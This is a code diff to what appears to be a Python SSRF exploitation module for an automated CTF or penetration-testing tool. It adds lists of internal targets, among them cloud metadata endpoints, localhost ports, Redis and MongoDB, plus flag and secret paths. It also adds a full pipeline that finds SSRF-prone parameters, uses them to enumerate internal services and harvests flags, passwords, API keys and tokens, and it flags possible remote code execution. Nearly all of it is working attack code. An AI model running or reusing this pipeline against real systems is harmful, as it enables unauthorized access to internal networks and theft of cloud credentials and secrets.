@@ -38,10 +38,13 @@ SSRF_INTERNAL_TARGETS = [
     ("http://metadata.google.internal/computeMetadata/v1/", "GCP Metadata", ""),
     ("http://169.254.169.254/metadata/instance?api-version=2021-02-01", "Azure Metadata", ""),
     ("http://100.100.100.200/latest/meta-data/", "Alibaba Metadata", ""),
-    # Internal services
+    # Internal services — common CTF & real-world ports
     ("http://127.0.0.1:80/", "Localhost HTTP", "<html"),
     ("http://127.0.0.1:8080/", "Localhost 8080", "<"),
+    ("http://127.0.0.1:8081/", "Internal Admin 8081", ""),
+    ("http://127.0.0.1:8888/", "Localhost 8888", ""),
     ("http://127.0.0.1:3000/", "Localhost 3000", "<"),
+    ("http://127.0.0.1:5000/", "Localhost 5000", ""),
     ("http://127.0.0.1:6379/", "Redis", "redis"),
     ("http://127.0.0.1:9200/", "Elasticsearch", "cluster"),
     ("http://127.0.0.1:27017/", "MongoDB", ""),
@@ -54,6 +57,14 @@ SSRF_INTERNAL_TARGETS = [
     ("http://10.0.0.1/", "Internal 10.0.0.1", "<"),
     ("http://172.17.0.1/", "Docker Gateway", "<"),
     ("http://192.168.1.1/", "Internal Gateway", "<"),
+]
+
+# Paths to try on every discovered internal service (flag/secret hunting)
+SSRF_FLAG_PATHS = [
+    "/flag", "/flag.txt", "/admin", "/admin/flag", "/secret",
+    "/api/flag", "/api/secret", "/api/admin", "/internal",
+    "/debug", "/debug/flag", "/env", "/config", "/status",
+    "/", "/shell", "/exec", "/cmd", "/run",
 ]
 
 # SSRF bypass techniques for filters
@@ -190,3 +201,189 @@ async def scan_for_ssrf(target: str, port: int = 80, use_tls: bool = False,
     tasks = [_test(p, pr) for p in paths for pr in SSRF_PARAMS[:15]]
     await asyncio.gather(*tasks)
     return results
+
+
+async def smart_ssrf_exploit(target: str, port: int = 80, use_tls: bool = False) -> dict:
+    """Full intelligent SSRF exploitation pipeline.
+
+    1. Discover API endpoints by probing the target
+    2. Extract hints about internal services from responses
+    3. Test every endpoint+param for SSRF
+    4. On SSRF hit: enumerate internal services dynamically
+    5. Hunt for flags/secrets on every reachable internal service
+
+    Returns dict with: vulnerable, flag, evidence, internal_services, rce_chain
+    """
+    import json as _json
+    result = {
+        "vulnerable": False,
+        "flag": "",
+        "evidence": [],
+        "internal_services": [],
+        "rce_chain": "",
+    }
+
+    scheme = "https" if use_tls else "http"
+
+    # ── STEP 1: Discover target endpoints and hints ──────────────────
+    discovered_endpoints = set()
+    discovered_internal = []  # (host, port, desc) from target hints
+
+    # Probe common info/discovery endpoints
+    probe_paths = ["/", "/info", "/status", "/api", "/api/v1", "/health",
+                   "/debug", "/config", "/.well-known", "/sitemap.xml",
+                   "/robots.txt", "/swagger.json", "/openapi.json"]
+
+    for probe in probe_paths:
+        try:
+            status, body, _ = await _http_request(target, port, probe, use_tls=use_tls, timeout=3)
+            if status == 200 and body:
+                # Try to parse JSON for endpoint/service hints
+                try:
+                    data = _json.loads(body)
+                    _extract_hints(data, discovered_endpoints, discovered_internal)
+                except (ValueError, TypeError):
+                    pass
+                # Look for URLs and paths in response
+                for match in re.finditer(r'"(/[a-zA-Z0-9_/.-]+)"', body):
+                    ep = match.group(1)
+                    if len(ep) < 50 and not ep.endswith(('.css', '.js', '.png', '.ico')):
+                        discovered_endpoints.add(ep)
+        except Exception:
+            pass
+
+    # Always include standard SSRF-prone endpoints
+    discovered_endpoints.update(["/fetch", "/proxy", "/load", "/url", "/redirect",
+                                  "/image", "/preview", "/webhook", "/api/fetch",
+                                  "/api/proxy", "/request"])
+
+    # ── STEP 2: Test every endpoint+param for SSRF ───────────────────
+    ssrf_hits = []
+    canary = "http://127.0.0.1:80/"
+    sem = asyncio.Semaphore(8)
+
+    async def _quick_ssrf_test(path, param):
+        async with sem:
+            test_path = f"{path}?{param}={urllib.parse.quote(canary)}"
+            try:
+                status, body, _ = await _http_request(target, port, test_path, use_tls=use_tls, timeout=4)
+                if status == 200 and body and len(body.strip()) > 2:
+                    # Verify it's not just the normal page
+                    normal_status, normal_body, _ = await _http_request(
+                        target, port, f"{path}?{param}=nothing", use_tls=use_tls, timeout=3)
+                    if body != normal_body:
+                        ssrf_hits.append((path, param, body))
+            except Exception:
+                pass
+
+    tasks = [_quick_ssrf_test(p, pr)
+             for p in discovered_endpoints
+             for pr in SSRF_PARAMS[:20]]
+    await asyncio.gather(*tasks)
+
+    if not ssrf_hits:
+        return result
+
+    result["vulnerable"] = True
+
+    # ── STEP 3: Use confirmed SSRF to enumerate internal services ────
+    # Use first confirmed hit for exploitation
+    ssrf_path, ssrf_param, _ = ssrf_hits[0]
+    result["evidence"].append(f"SSRF confirmed: {ssrf_path}?{ssrf_param}=<url>")
+
+    # Build internal targets list: static + discovered
+    internal_targets = list(SSRF_INTERNAL_TARGETS)
+    for host, iport, desc in discovered_internal:
+        base = f"http://{host}:{iport}"
+        internal_targets.insert(0, (f"{base}/", desc, ""))  # prioritize discovered
+
+    reachable_services = []
+
+    async def _probe_internal(internal_url, desc, indicator):
+        async with sem:
+            probe_url = f"{ssrf_path}?{ssrf_param}={urllib.parse.quote(internal_url)}"
+            try:
+                status, body, _ = await _http_request(target, port, probe_url, use_tls=use_tls, timeout=5)
+                if status == 200 and body and len(body.strip()) > 2:
+                    reachable_services.append((internal_url, desc, body))
+            except Exception:
+                pass
+
+    tasks = [_probe_internal(url, desc, ind) for url, desc, ind in internal_targets]
+    await asyncio.gather(*tasks)
+
+    for url, desc, body in reachable_services:
+        result["internal_services"].append({"url": url, "desc": desc, "response_preview": body[:200]})
+
+    # ── STEP 4: Hunt for flags on every reachable internal service ────
+    flag_pattern = re.compile(r'flag\{[^}]+\}', re.IGNORECASE)
+
+    async def _hunt_flag(base_url, desc):
+        async with sem:
+            for flag_path in SSRF_FLAG_PATHS:
+                full_url = base_url.rstrip("/") + flag_path
+                probe_url = f"{ssrf_path}?{ssrf_param}={urllib.parse.quote(full_url)}"
+                try:
+                    status, body, _ = await _http_request(target, port, probe_url, use_tls=use_tls, timeout=4)
+                    if status == 200 and body:
+                        # Check for flag
+                        fm = flag_pattern.search(body)
+                        if fm:
+                            result["flag"] = fm.group(0)
+                            result["evidence"].append(f"FLAG via SSRF -> {full_url}")
+                            return True
+                        # Check for secrets/RCE opportunities
+                        if any(kw in body.lower() for kw in ["root:", "password", "secret_key", "api_key", "token"]):
+                            result["evidence"].append(f"Sensitive data at {full_url}: {body[:100]}")
+                        if any(kw in body.lower() for kw in ["admin", "shell", "exec", "command"]):
+                            result["evidence"].append(f"Potential RCE at {full_url}")
+                            result["rce_chain"] = f"SSRF -> {desc} -> {flag_path}"
+                except Exception:
+                    pass
+        return False
+
+    # Hunt on all reachable services
+    for url, desc, body in reachable_services:
+        # Check the initial response for a flag first
+        fm = flag_pattern.search(body)
+        if fm:
+            result["flag"] = fm.group(0)
+            result["evidence"].append(f"FLAG in initial probe of {url}")
+            return result
+
+    # Deep hunt across all paths
+    tasks = [_hunt_flag(url, desc) for url, desc, _ in reachable_services]
+    await asyncio.gather(*tasks)
+
+    return result
+
+
+def _extract_hints(data, endpoints: set, internal: list):
+    """Recursively extract endpoint and internal service hints from JSON."""
+    if isinstance(data, dict):
+        for key, val in data.items():
+            if key in ("endpoints", "routes", "paths"):
+                if isinstance(val, list):
+                    for ep in val:
+                        if isinstance(ep, str) and ep.startswith("/"):
+                            endpoints.add(ep)
+            if key in ("services", "internal_services", "backends"):
+                if isinstance(val, list):
+                    for svc in val:
+                        if isinstance(svc, str) and ":" in svc:
+                            parts = svc.rsplit(":", 1)
+                            try:
+                                internal.append((parts[0], int(parts[1]), f"Discovered: {svc}"))
+                            except ValueError:
+                                pass
+            if key in ("hint", "message", "info") and isinstance(val, str):
+                # Extract host:port patterns from hints
+                for m in re.finditer(r'(\w+):(\d{2,5})', val):
+                    try:
+                        internal.append((m.group(1), int(m.group(2)), f"Hint: {m.group(0)}"))
+                    except ValueError:
+                        pass
+            _extract_hints(val, endpoints, internal)
+    elif isinstance(data, list):
+        for item in data:
+            _extract_hints(item, endpoints, internal)
